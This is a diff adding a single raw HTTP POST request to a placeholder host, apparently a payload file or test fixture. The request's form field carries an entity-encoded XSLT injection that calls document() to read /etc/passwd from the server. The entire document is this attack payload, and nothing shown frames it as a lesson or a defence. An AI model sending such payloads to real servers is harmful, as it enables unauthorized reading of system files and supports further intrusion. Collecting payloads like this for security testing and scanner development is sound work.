@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 87
+Connection: close
+
+q=&#x3C;xsl:value-of select=&#x22;document(&#x27;file:///etc/passwd&#x27;)&#x22;/&#x3E;
